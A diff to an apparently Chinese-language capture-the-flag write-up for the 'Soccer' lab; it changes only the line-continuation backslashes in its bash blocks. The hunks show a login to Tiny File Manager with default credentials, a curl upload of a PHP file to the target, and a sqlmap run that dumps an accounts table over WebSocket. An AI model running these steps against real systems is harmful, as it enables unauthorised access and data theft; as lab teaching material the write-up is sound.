@@ -41,15 +41,15 @@ echo file_get_contents('/etc/nginx/conf.d/soccer.conf');
 Tiny File Manager 2.4.3 的默认管理员凭据为 `admin` / `admin@123`。也可以用 HTTP 请求复现登录与上传过程：
 
 ~~~bash
-curl -sS -L -c fm.cookies -b fm.cookies \\
-  -H 'Host: soccer.htb' \\
-  -d 'fm_usr=admin&fm_pwd=admin%40123' \\
+curl -sS -L -c fm.cookies -b fm.cookies \
+  -H 'Host: soccer.htb' \
+  -d 'fm_usr=admin&fm_pwd=admin%40123' \
   http://TARGET_IP:8080/tiny/index.php
 
-curl -sS -L -c fm.cookies -b fm.cookies \\
-  -H 'Host: soccer.htb' \\
-  -F 'fullpath=audit.php' \\
-  -F 'file=@audit.php;type=application/x-php' \\
+curl -sS -L -c fm.cookies -b fm.cookies \
+  -H 'Host: soccer.htb' \
+  -F 'fullpath=audit.php' \
+  -F 'file=@audit.php;type=application/x-php' \
   'http://TARGET_IP:8080/tiny/index.php?p='
 ~~~
 
@@ -118,10 +118,10 @@ ws.close()
 当前 Lab 将版本化 Flag 保存在 MariaDB 的 `soccer_db.accounts` 表中，目标记录为 `player`。可以使用支持 WebSocket 的 SQL 注入工具，并附带当前登录会话 Cookie：
 
 ~~~bash
-sqlmap -u 'ws://soc-player.soccer.htb:9091' \\
-  --data='{"id":"1234"}' \\
-  -H 'Cookie: soccer.sid=<你的登录会话值>' \\
-  --dbms=mysql --batch --level=5 --risk=3 \\
+sqlmap -u 'ws://soc-player.soccer.htb:9091' \
+  --data='{"id":"1234"}' \
+  -H 'Cookie: soccer.sid=<你的登录会话值>' \
+  --dbms=mysql --batch --level=5 --risk=3 \
   -D soccer_db -T accounts -C username,goal --dump
 ~~~
 
